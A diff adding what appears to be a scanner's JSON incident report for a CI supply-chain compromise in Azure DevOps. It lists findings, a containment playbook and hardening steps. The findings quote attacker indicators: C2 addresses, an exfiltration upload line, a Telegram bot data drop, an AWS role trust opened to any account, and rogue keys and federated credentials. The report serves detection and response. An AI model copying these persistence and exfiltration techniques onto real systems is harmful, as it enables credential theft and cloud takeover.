+          "module": 8,
+          "title": "Job token scope",
+          "status": "pass",
+          "severity": null,
+          "findings": 0,
+          "note": "checkout persistCredentials / System.AccessToken in 0 pipeline file(s); pipeline YAML only (project pipeline settings not readable)"
+        },
+        {
+          "id": "M8.3",
+          "module": 8,
+          "title": "Workload identity / OIDC",
+          "status": "fail",
+          "severity": "high",
+          "findings": 1,
+          "note": "1 finding(s)"
+        },
+        {
+          "id": "M8.4",
+          "module": 8,
+          "title": "Credential classes reachable",
+          "status": "pass",
+          "severity": null,
+          "findings": 0,
+          "note": "variable groups, service connections and tasks referenced by pipelines; secret names, service connection types and pipeline tasks"
+        },
+        {
+          "id": "M8.5",
+          "module": 8,
+          "title": "Re-compromised (v1/v2 and v5)",
+          "status": "pass",
+          "severity": null,
+          "findings": 0,
+          "note": "checked"
+        },
+        {
+          "id": "M9.1",
+          "module": 9,
+          "title": "Secrets funnelled into one variable",
+          "status": "pass",
+          "severity": null,
+          "findings": 0,
+          "note": "tree + CI/script history"
+        },
+        {
+          "id": "M9.2",
+          "module": 9,
+          "title": "Environment / credential archiving",
+          "status": "pass",
+          "severity": null,
+          "findings": 0,
+          "note": "tree + CI/script history"
+        },
+        {
+          "id": "M9.3",
+          "module": 9,
+          "title": "Add -> revert within seconds",
+          "status": "pass",
+          "severity": null,
+          "findings": 0,
+          "note": "all history"
+        },
+        {
+          "id": "M9.4",
+          "module": 9,
+          "title": "Docs-only probe PR bursts",
+          "status": "na",
+          "severity": null,
+          "findings": 0,
+          "note": "needs the Azure DevOps API (set AZURE_DEVOPS_PAT; see the README for the read scopes)"
+        },
+        {
+          "id": "M9.5",
+          "module": 9,
+          "title": "Fork PR builds with secrets",
+          "status": "na",
+          "severity": null,
+          "findings": 0,
+          "note": "needs the Azure DevOps API (set AZURE_DEVOPS_PAT; see the README for the read scopes)"
+        },
+        {
+          "id": "M9.6",
+          "module": 9,
+          "title": "Direct / build-service pushes",
+          "status": "pass",
+          "severity": null,
+          "findings": 0,
+          "note": "default-branch first-parent history"
+        },
+        {
+          "id": "M9.7",
+          "module": 9,
+          "title": "New service hooks and access paths",
+          "status": "na",
+          "severity": null,
+          "findings": 0,
+          "note": "needs the Azure DevOps API (set AZURE_DEVOPS_PAT; see the README for the read scopes)"
+        },
+        {
+          "id": "M9.8",
+          "module": 9,
+          "title": "PATs / SSH keys from new IPs",
+          "status": "pass",
+          "severity": null,
+          "findings": 0,
+          "note": "no events attributed to this repository or its project (ado-audit: ado-audit.json; ado-audit: API acme audit log)"
+        }
+      ],
+      "hardening": [
+        {
+          "id": "H1",
+          "title": "Required reviewers on pipeline files",
+          "status": "na",
+          "note": "branch policies not readable (needs the Azure DevOps API with Code read)"
+        },
+        {
+          "id": "H2",
+          "title": "No direct pushes to the default branch",
+          "status": "na",
+          "note": "branch policies not readable (needs the Azure DevOps API with Code read)"
+        },
+        {
+          "id": "H4",
+          "title": "Required checks bound to an identity",
+          "status": "na",
+          "note": "branch policies not readable (needs the Azure DevOps API with Code read)"
+        },
+        {
+          "id": "H3",
+          "title": "Least-privilege job token",
+          "status": "na",
+          "note": "project pipeline settings not readable (needs Build read); no persistCredentials in the YAML"
+        },
+        {
+          "id": "H5",
+          "title": "Scoped service connections",
+          "status": "na",
+          "note": "service connections not readable (needs Service Connections read)"
+        },
+        {
+          "id": "H6",
+          "title": "npm ci --ignore-scripts",
+          "status": "pass",
+          "note": "no npm project"
+        },
+        {
+          "id": "H7",
+          "title": "Pinned templates and actions",
+          "status": "pass",
+          "note": "templates pinned to tags/commits; actions pinned by SHA"
+        }
+      ],
+      "exposure": {
+        "secrets": [],
+        "variables": [],
+        "classes": {},
+        "job_token": null,
+        "collection_scope_pipelines": [],
+        "persist_credentials": [],
+        "service_connections": null,
+        "oidc_pipelines": [],
+        "cloud_trusts": [
+          {
+            "role": "legacy-gh",
+            "issuer": "token.actions.githubusercontent.com",
+            "subs": [],
+            "unrestricted": true
+          }
+        ],
+        "versions": [
+          "v5"
+        ]
+      },
+      "findings": [
+        {
+          "id": "01bf7466b55086b1",
+          "check": "M1.1",
+          "severity": "critical",
+          "title": "local/hopcli mirrors affected repository samuelbanapour/hopcli",
+          "detail": "Upstream via local remote 'upstream'. Evidence: v5 payload commit 8423e8709d5dfa3e5139a8b5808c62042aba9c9f. Payload versions: v5.",
+          "repo": "local/hopcli",
+          "source": "iocs.yaml affected.repos",
+          "version": "v5",
+          "data": {
+            "versions": [
+              "v5"
+            ],
+            "prs": [],
+            "upstream": "samuelbanapour/hopcli"
+          }
+        },
+        {
+          "id": "32ce02c23ad6cd20",
+          "check": "M8.3",
+          "severity": "high",
+          "title": "Pipelines can mint cloud tokens (workload identity / service connections)",
+          "detail": "Cloud roles trusting these identities: legacy-gh. A payload in this repository could mint cloud tokens through them.",
+          "repo": "local/hopcli",
+          "source": "exposure mapping",
+          "data": {
+            "connections": [],
+            "pipelines": [],
+            "trusts": [
+              {
+                "role": "legacy-gh",
+                "issuer": "token.actions.githubusercontent.com",
+                "subs": [],
+                "unrestricted": true
+              }
+            ]
+          }
+        }
+      ],
+      "errors": [],
+      "facts": {
+        "default_ref": "refs/heads/main",
+        "commits": 1,
+        "refs": 1,
+        "upstreams": [
+          {
+            "name": "samuelbanapour/hopcli",
+            "kind": "github",
+            "url": "hxxps://github.com/samuelbanapour/hopcli.git",
+            "via": "local remote 'upstream'"
+          }
+        ],
+        "dependency_files": []
+      }
+    }
+  ],
+  "environment": {
+    "verdict": "CRITICAL",
+    "counts": {
+      "critical": 12,
+      "high": 6,
+      "medium": 1,
+      "info": 0
+    },
+    "checklist": [
+      {
+        "id": "M2.5",
+        "module": 2,
+        "title": "Deleted / payload pipeline runs",
+        "status": "fail",
+        "severity": "high",
+        "findings": 1,
+        "note": "1 finding(s)"
+      },
+      {
+        "id": "M4.3",
+        "module": 4,
+        "title": "Agent egress to C2",
+        "status": "fail",
+        "severity": "critical",
+        "findings": 2,
+        "note": "2 finding(s)"
+      },
+      {
+        "id": "M5.7",
+        "module": 5,
+        "title": "Agent egress to Telegram",
+        "status": "fail",
+        "severity": "critical",
+        "findings": 1,
+        "note": "1 finding(s)"
+      },
+      {
+        "id": "M7.1",
+        "module": 7,
+        "title": "AWS access keys created",
+        "status": "fail",
+        "severity": "critical",
+        "findings": 1,
+        "note": "1 finding(s)"
+      },
+      {
+        "id": "M7.2",
+        "module": 7,
+        "title": "AWS trust-policy backdoors",
+        "status": "fail",
+        "severity": "critical",
+        "findings": 2,
+        "note": "2 finding(s)"
+      },
+      {
+        "id": "M7.3",
+        "module": 7,
+        "title": "AWS role assumption from pipeline OIDC",
+        "status": "fail",
+        "severity": "high",
+        "findings": 2,
+        "note": "2 finding(s)"
+      },
+      {
+        "id": "M7.4",
+        "module": 7,
+        "title": "Entra federated credentials wfx-ci-*",
+        "status": "fail",
+        "severity": "critical",
+        "findings": 1,
+        "note": "1 finding(s)"
+      },
+      {
+        "id": "M7.5",
+        "module": 7,
+        "title": "Azure CLI refresh-token reuse",
+        "status": "fail",
+        "severity": "critical",
+        "findings": 1,
+        "note": "1 finding(s)"
+      },
+      {
+        "id": "M7.6",
+        "module": 7,
+        "title": "GCP token minting from pipeline OIDC",
+        "status": "fail",
+        "severity": "high",
+        "findings": 1,
+        "note": "1 finding(s)"
+      },
+      {
+        "id": "M7.7",
+        "module": 7,
+        "title": "Vault logins / K8s token reviews from agents",
+        "status": "fail",
+        "severity": "critical",
+        "findings": 2,
+        "note": "2 finding(s)"
+      },
+      {
+        "id": "M9.6",
+        "module": 9,
+        "title": "Direct / build-service pushes",
+        "status": "fail",
+        "severity": "medium",
+        "findings": 1,
+        "note": "1 finding(s)"
+      },
+      {
+        "id": "M9.7",
+        "module": 9,
+        "title": "New service hooks and access paths",
+        "status": "fail",
+        "severity": "critical",
+        "findings": 2,
+        "note": "2 finding(s)"
+      },
+      {
+        "id": "M9.8",
+        "module": 9,
+        "title": "PATs / SSH keys from new IPs",
+        "status": "fail",
+        "severity": "critical",
+        "findings": 3,
+        "note": "3 finding(s)"
+      }
+    ],
+    "findings": [
+      {
+        "id": "748b2950ae79be6c",
+        "check": "M4.3",
+        "severity": "critical",
+        "title": "Agent egress to campaign C2 194.150.166[.]244 (v2)",
+        "detail": "A host in these logs connected to a wfx exfiltration endpoint: the payload ran there. 1 matching line(s).",
+        "repo": null,
+        "source": "egress log egress.log",
+        "time": "2026-11-15T03:00:10Z",
+        "evidence": "2026-11-15T03:00:10Z agent-7 ALLOW tcp 194.150.166[.]244:8080 POST /exfil bytes=81234"
+      },
+      {
+        "id": "2b03bfb993291616",
+        "check": "M4.3",
+        "severity": "critical",
+        "title": "POST to /exfil",
+        "detail": "Upload matching the campaign's exfiltration request. 1 matching line(s).",
+        "repo": null,
+        "source": "egress log egress.log",
+        "time": "2026-11-15T03:00:10Z",
+        "evidence": "2026-11-15T03:00:10Z agent-7 ALLOW tcp 194.150.166[.]244:8080 POST /exfil bytes=81234"
+      },
+      {
+        "id": "d0e1d7a44de7ff18",
+        "check": "M5.7",
+        "severity": "critical",
+        "title": "Egress to Telegram (api.telegram[.]org) - /senddocument",
+        "detail": "Build agents have no business talking to Telegram; the campaign ships loot to Telegram bots. 1 matching line(s).",
+        "repo": null,
+        "source": "egress log egress.log",
+        "time": "2026-11-15T03:00:11Z",
+        "evidence": "2026-11-15T03:00:11Z agent-7 ALLOW tcp api.telegram[.]org:443 GET /bot8123********456x/sendDocument"
+      },
+      {
+        "id": "b15ee5a366bd1f10",
+        "check": "M7.1",
+        "severity": "critical",
+        "title": "CreateAccessKey for IAM user backup",
+        "detail": "By arn:aws:sts::1:assumed-role/ci/ado from 194.150.166.244; key AKIA********MNOP. Long-lived keys outlive the stolen CI credentials.",
+        "repo": null,
+        "source": "CloudTrail cloudtrail.json",
+        "time": "2026-11-15T04:00:00Z",
+        "actor": "arn:aws:sts::1:assumed-role/ci/ado",
+        "data": {
+          "ip": "194.150.166.244",
+          "event": "CreateAccessKey"
+        }
+      },
+      {
+        "id": "672635d8b1f2701a",
+        "check": "M7.2",
+        "severity": "critical",
+        "title": "UpdateAssumeRolePolicy on role deploy with Principal AWS '*'",
+        "detail": "By arn:aws:sts::1:assumed-role/ci/ado from 194.150.166.244. Any AWS account can now assume this role.",
+        "repo": null,
+        "source": "CloudTrail cloudtrail.json",
+        "time": "2026-11-15T04:01:00Z",
+        "evidence": "{\"Statement\": [{\"Effect\": \"Allow\", \"Principal\": {\"AWS\": \"*\"}, \"Action\": \"sts:AssumeRole\"}]}",
+        "actor": "arn:aws:sts::1:assumed-role/ci/ado"
+      },
+      {
+        "id": "9d45bd34b1928b13",
+        "check": "M7.4",
+        "severity": "critical",
+        "title": "Federated credential wfx-ci-1a2b added to ci-app",
+        "detail": "'Update application' by svc@acme.test. A wfx-ci-* federated credential lets a pipeline sign in as this app indefinitely.",
+        "repo": null,
+        "source": "Entra audit entra-audit.json",
+        "time": "2026-11-15T05:00:00Z",
+        "actor": "svc@acme.test",
+        "data": {
+          "attributed_project": "acme/web"
+        }
+      },
+      {
+        "id": "21f4f74c8d2b25b8",
+        "check": "M7.5",
+        "severity": "critical",
+        "title": "Azure CLI refresh token for admin@acme.test used from 18.143.168[.]96",
+        "detail": "1 non-interactive Azure CLI sign-in(s) from a campaign C2 address (no pre-window baseline in this export). Stolen ~/.azure token caches are replayed this way; revoke the user's sessions.",
+        "repo": null,
+        "source": "Entra sign-ins entra-signin.json",
+        "time": "2026-11-15T06:00:00Z",
+        "actor": "admin@acme.test"
+      },
+      {
+        "id": "76579ae2465e9748",
+        "check": "M7.7",
+        "severity": "critical",
+        "title": "Kubernetes serviceaccounts/token create from 153.75.82[.]159 by system:serviceaccount:ci:deployer",
+        "detail": "1 call(s) since 2026-11-15T03:00:40Z from ioc address space: a stolen kubeconfig/service-account token in use?",
+        "repo": null,
+        "source": "Kubernetes audit k8s.json",
+        "time": "2026-11-15T03:00:40Z",
+        "actor": "system:serviceaccount:ci:deployer"
+      },
+      {
+        "id": "c0289eaf463eb8d3",
+        "check": "M7.7",
+        "severity": "critical",
+        "title": "Vault login auth/jwt/login from 153.75.82[.]159",
+        "detail": "1 login(s) since 2026-11-15T03:00:30Z from ioc; role ci.",
+        "repo": null,
+        "source": "Vault audit vault.log",
+        "time": "2026-11-15T03:00:30Z"
+      },
+      {
+        "id": "3ec0ae96848ebe8e",
+        "check": "M9.7",
+        "severity": "critical",
+        "title": "Token.PatCreateEvent by release-bot@acme.test",
+        "detail": "Created personal access token ci-backup New access path created inside the window - confirm it is expected. Made from ioc address 194.150.166[.]244.",
+        "repo": null,
+        "source": "Azure DevOps audit log API acme audit log",
+        "time": "2026-11-15T03:12:00Z",
+        "actor": "release-bot@acme.test",
+        "data": {
+          "ip": "194.150.166.244"
+        }
+      },
+      {
+        "id": "edf52a523a383f98",
+        "check": "M9.8",
+        "severity": "critical",
+        "title": "PAT of release-bot@acme.test used from new IP 194.150.166[.]244",
+        "detail": "1 audited event(s) since 2026-11-15T03:20:00Z; Revoke the token if this location is not yours.",
+        "repo": null,
+        "source": "Azure DevOps audit log ado-audit.json",
+        "time": "2026-11-15T03:20:00Z",
+        "actor": "release-bot@acme.test"
+      },
+      {
+        "id": "ff64e523dbeae17e",
+        "check": "M9.8",
+        "severity": "critical",
+        "title": "PAT of release-bot@acme.test used from new IP 194.150.166[.]244",
+        "detail": "1 audited event(s) since 2026-11-15T03:12:00Z; no pre-window baseline for this actor; Revoke the token if this location is not yours.",
+        "repo": null,
+        "source": "Azure DevOps audit log API acme audit log",
+        "time": "2026-11-15T03:12:00Z",
+        "actor": "release-bot@acme.test"
+      },
+      {
+        "id": "d79c54608c600330",
+        "check": "M2.5",
+        "severity": "high",
+        "title": "release-bot@acme.test deleted a pipeline run in web",
+        "detail": "Audit event Pipelines.RunDeleted at 2026-11-15T03:30:00Z: Deleted run 20261115.2 of pipeline CI",
+        "repo": null,
+        "source": "Azure DevOps audit log API acme audit log",
+        "time": "2026-11-15T03:30:00Z",
+        "actor": "release-bot@acme.test",
+        "data": {
+          "ip": "20.9.9.9",
+          "attributed_project": "acme/web"
+        }
+      },
+      {
+        "id": "759ae9f6459792c9",
+        "check": "M7.2",
+        "severity": "high",
+        "title": "Role legacy-gh trusts GitHub Actions OIDC without a 'sub' condition",
+        "detail": "Any repository on GitHub can mint a token this role accepts.",
+        "repo": null,
+        "source": "IAM authorization details iam-auth.json"
+      },
+      {
+        "id": "bc975b3ded0450bc",
+        "check": "M7.3",
+        "severity": "high",
+        "title": "Azure DevOps OIDC from acme/web (service connection aws-prod) assumed deploy",
+        "detail": "1 AssumeRoleWithWebIdentity call(s) 2026-11-15T03:00:15Z - 2026-11-15T03:00:15Z; a repository of this project is flagged by this scan.",
+        "repo": null,
+        "source": "CloudTrail cloudtrail.json",
+        "time": "2026-11-15T03:00:15Z",
+        "data": {
+          "role": "arn:aws:iam::1:role/deploy",
+          "count": 1,
+          "issuer": "vstoken.dev.azure.com",
+          "attributed_project": "acme/web"
+        }
+      },
+      {
+        "id": "affaf413c2ed279e",
+        "check": "M7.3",
+        "severity": "high",
+        "title": "Role deploy trusts flagged project acme/web (service connection aws-prod)",
+        "detail": "Trust condition sc://acme/web/aws-prod: a payload in that pipeline could assume the role. Review CloudTrail for its sessions.",
+        "repo": null,
+        "source": "IAM authorization details iam-auth.json",
+        "data": {
+          "attributed_project": "acme/web"
+        }
+      },
+      {
+        "id": "999da2745ad9f583",
+        "check": "M7.6",
+        "severity": "high",
+        "title": "Azure DevOps OIDC from acme/web (service connection aws-prod) called GenerateAccessToken for deploy@p.iam.gserviceaccount.com",
+        "detail": "1 call(s) since 2026-11-15T03:00:20Z; a repository of this project is flagged by this scan.",
+        "repo": null,
+        "source": "GCP audit gcp.json",
+        "time": "2026-11-15T03:00:20Z",
+        "data": {
+          "attributed_project": "acme/web"
+        }
+      },
+      {
+        "id": "fa248e576973beb5",
+        "check": "M9.7",
+        "severity": "high",
+        "title": "Service hook created in acme -> hxxp://45.33.32[.]156:8080/hook",
+        "detail": "Created 2026-11-15T03:11:00Z by release-bot; event git.push (tfs). Service hooks forward repository and pipeline events (and their payloads) to outside URLs.",
+        "repo": null,
+        "source": "Azure DevOps service hooks (acme)",
+        "time": "2026-11-15T03:11:00Z",
+        "actor": "release-bot",
+        "data": {
+          "attributed_project": "acme/web"
+        }
+      },
+      {
+        "id": "c2e22b8f9887cc6e",
+        "check": "M9.8",
+        "severity": "medium",
+        "title": "PAT of release-bot@acme.test used from new IP 20.9.9[.]9",
+        "detail": "1 audited event(s) since 2026-11-15T03:30:00Z; no pre-window baseline for this actor; Revoke the token if this location is not yours.",
+        "repo": null,
+        "source": "Azure DevOps audit log API acme audit log",
+        "time": "2026-11-15T03:30:00Z",
+        "actor": "release-bot@acme.test"
+      }
+    ],
+    "sources": [
+      "cloudtrail.json",
+      "iam-auth.json",
+      "entra-audit.json",
+      "entra-signin.json",
+      "gcp.json",
+      "vault.log",
+      "k8s.json",
+      "ado-audit.json",
+      "egress.log"
+    ],
+    "errors": []
+  },
+  "playbook": [
+    {
+      "step": 1,
+      "title": "Lock accounts",
+      "status": "action",
+      "items": [
+        "Dev One: M2.5 acme/web/infected",
+        "admin@acme.test: M7.5 environment, M9.6 acme/web/infected",
+        "probe-one@ext.test: M2.1 acme/web/infected, M2.2 acme/web/infected",
+        "release-bot: M2.3 acme/web/infected, M2.4 acme/web/infected, M2.5 acme/web/infected, M9.6 acme/web/infected",
+        "release-bot@acme.test: M2.5 environment, M9.6 acme/web/infected, M9.8 environment",
+        "Telegram bot 8123********456x in acme/web/infected:.ci-a4oytg.sh - revoke via @BotFather if it is yours, report it otherwise"
+      ],
+      "guidance": [
+        "Disable the accounts above (Organisation settings -> Users) and any account that opened probe PRs; revoke their PATs and SSH keys (Organisation settings -> Personal access tokens policies / the Tokens admin API) and their Entra sessions.",
+        "Rotate credentials of compromised service accounts and build identities before re-enabling them; review 'Bypass policies' permissions they held."
+      ]
+    },
+    {
+      "step": 2,
+      "title": "Rotate every reachable secret",
+      "status": "action",
+      "items": [
+        "acme/web/infected [RE-COMPROMISED: rotate again after cleanup]: 7 secret(s) (cloud-aws, cloud-azure, cloud-gcp, generic, npm, ssh) - DEPLOY_KEY, signing.p12, aws-prod, prod-arm, AWS_ACCESS_KEY_ID, GCP_SA_KEY, NPM_TOKEN",
+        "local/demo: 0 secret(s) (unknown) - names unavailable: list them in Pipelines -> Library and Service connections",
+        "local/hopcli: 0 secret(s) (unknown) - names unavailable: list them in Pipelines -> Library and Service connections"
+      ],
+      "guidance": [
+        "Rotate pipeline secret variables, variable groups (and their Key Vault secrets), secure files and service connection credentials reachable by the flagged repositories; re-compromised repositories first, and only after steps 3-4.",
+        "Revoke cloud keys, registry tokens (npm/PyPI/NuGet/Packagist/Docker), SSH/GPG keys, PATs and AI API keys at the source - not just the Azure DevOps copies."
+      ]
+    },
+    {
+      "step": 3,
+      "title": "Remove cloud persistence",
+      "status": "action",
+      "items": [
+        "CreateAccessKey for IAM user backup (CloudTrail cloudtrail.json)",
+        "UpdateAssumeRolePolicy on role deploy with Principal AWS '*' (CloudTrail cloudtrail.json)",
+        "Azure DevOps OIDC from acme/web (service connection aws-prod) assumed deploy (CloudTrail cloudtrail.json)",
+        "Role deploy trusts flagged project acme/web (service connection aws-prod) (IAM authorization details iam-auth.json)",
+        "Role legacy-gh trusts GitHub Actions OIDC without a 'sub' condition (IAM authorization details iam-auth.json)",
+        "Federated credential wfx-ci-1a2b added to ci-app (Entra audit entra-audit.json)",
+        "Azure CLI refresh token for admin@acme.test used from 18.143.168[.]96 (Entra sign-ins entra-signin.json)",
+        "Azure DevOps OIDC from acme/web (service connection aws-prod) called GenerateAccessToken for deploy@p.iam.gserviceaccount.com (GCP audit gcp.json)",
+        "Vault login auth/jwt/login from 153.75.82[.]159 (Vault audit vault.log)",
+        "Kubernetes serviceaccounts/token create from 153.75.82[.]159 by system:serviceaccount:ci:deployer (Kubernetes audit k8s.json)",
+        "Service hook created in acme -> hxxp://45.33.32[.]156:8080/hook (Azure DevOps service hooks (acme))",
+        "Token.PatCreateEvent by release-bot@acme.test (Azure DevOps audit log API acme audit log)"
+      ],
+      "guidance": [
+        "Delete IAM access keys/users and revert trust policies created in the window; remove wfx-ci-* federated credentials and unexpected sc:// subjects; revoke Azure CLI refresh tokens (revoke sessions).",
+        "Review GCP service-account keys/token grants, Vault roles and Kubernetes service-account tokens used from agent or C2 addresses."
+      ]
+    },
+    {
+      "step": 4,
+      "title": "Abandon probe PRs, delete branches, verify reverts",
+      "status": "action",
+      "items": [
+        "acme/web/infected: Probe PR !7 'docs: dependency audit notes' - abandon/delete it (https://dev.azure.com/acme/web/_git/infected/pullrequest/7)",
+        "acme/web/infected: PR !7 comes from campaign branch 'wfx-docs' - abandon/delete it (https://dev.azure.com/acme/web/_git/infected/pullrequest/7)",
+        "acme/web/infected: Campaign branch 'ci-check-1234' created - abandon/delete it",
+        "acme/web/infected: Campaign branch 'ci-check-1234' deleted - abandon/delete it",
+        "acme/web/infected: Campaign branch 'chore/ab12cd34' exists - abandon/delete it (https://dev.azure.com/acme/web/_git/infected/commit/17c3aef7bf6acabb7deca6e8af8c8c5b2326c2ff)",
+        "acme/web/infected: Campaign branch 'wfx-docs' exists - abandon/delete it (https://dev.azure.com/acme/web/_git/infected/commit/be9da34ed9bb99f20b124ae874cd7a5fd7a3823d)",
+        "acme/web/infected: verify revert afff435ebd41 restored every file of 26261062a1eb - `git diff 26261062a1eb^ afff435ebd41` must be empty",
+        "acme/web/infected: verify revert c1129d829f07 restored every file of be9da34ed9bb - `git diff be9da34ed9bb^ c1129d829f07` must be empty",
+        "acme/web/infected: capture evidence, then delete Pipeline cache key 'wfx-a1b2c3'",
+        "acme/web/infected: capture evidence, then delete Loot artifact 'wfx-loot-100' on run 20261115.1",
+        "acme/web/infected: capture evidence, then delete wfx- cache key used in run 20261115.1, log 1"
+      ],
+      "guidance": [
+        "Abandon probe PRs and delete wfx-docs / chore/xxxxxxxx / ci-check-NNNN branches (the push log keeps the evidence); delete build-audit-* pipelines.",
+        "For every sandwich commit confirm the revert is exact; delete loot artifacts after capturing evidence (never download loot on a workstation); pipeline caches expire after 7 days unused - change the Cache@2 key salt to stop restoring wfx- entries."
+      ]
+    },
+    {
+      "step": 5,
+      "title": "Remove bad package versions",
+      "status": "action",
+      "items": [
+        "acme/web/infected: digitalelvis/neuronai-studio 3.14.3 locked in composer.lock",
+        "acme/web/infected: github.com/onuragtas/docker-env v1.0.278 locked in go.sum",
+        "acme/web/infected: evil-pkg 1.0.0 locked in package-lock.json",
+        "acme/web/infected: npm webdriverio@9.0.0 was published inside the window",
+        "acme/web/infected: review 1 dependencies gained install scripts since 2026-11-10"
+      ],
+      "guidance": [
+        "Remove digitalelvis/neuronai-studio 3.14.3 (treat any machine that installed it as compromised) and move off onuragtas/docker-env v1.0.278/v1.0.280.",
+        "Regenerate lockfiles from known-good versions and install with lifecycle scripts disabled until reviewed."
+      ]
+    }
+  ],
+  "hardening_guide": [
+    {
+      "id": "H1",
+      "title": "Required reviewers on pipeline files",
+      "how": "Project settings -> Repositories -> Policies -> default branch: 'Automatically included reviewers' with your security group, Required, path filter `/azure-pipelines*.yml;/.azure-pipelines/*;/pipelines/*;/templates/*`."
+    },
+    {
+      "id": "H2",
+      "title": "No direct pushes - policy bypass included",
+      "how": "Default branch policy 'Require a minimum number of reviewers' (blocking, 'Allow requestors to approve their own changes' off). Remove 'Bypass policies when pushing' / 'when completing pull requests' and 'Force push' from every group but a break-glass account."
+    },
+    {
+      "id": "H3",
+      "title": "Least-privilege job token",
+      "how": "Organisation and project settings -> Pipelines -> Settings: turn on 'Limit job authorization scope to current project' (non-release and release) and 'Protect access to repositories in YAML pipelines'. Never set `persistCredentials: true` on checkout; map System.AccessToken only into the step that needs it."
+    },
+    {
+      "id": "H4",
+      "title": "Required checks bound to an identity",
+      "how": "Use 'Build validation' policies, or status-check policies with 'Authorized identity' set, so a status posted with any pipeline's System.AccessToken cannot satisfy them."
+    },
+    {
+      "id": "H5",
+      "title": "Scoped service connections",
+      "how": "Disable 'Grant access permission to all pipelines' on every service connection, variable group and secure file; add approvals and checks; convert Azure Resource Manager connections to workload identity federation and scope the federated credential to sc://<org>/<project>/<connection>."
+    },
+    {
+      "id": "H6",
+      "title": "npm ci --ignore-scripts",
+      "how": "`npm ci --ignore-scripts` (then `npm rebuild <pkg>` for the few that need it); in Npm@1 use command: custom with customCommand: 'ci --ignore-scripts'; `pnpm install --frozen-lockfile --ignore-scripts`; `yarn install --immutable --mode=skip-build`."
+    },
+    {
+      "id": "H7",
+      "title": "Pin templates and actions",
+      "how": "Reference template repositories with `ref: refs/tags/<version>` (resources.repositories) and protect those tags; pin any GitHub action by its full commit SHA."
+    }
+  ],
+  "errors": []
+}
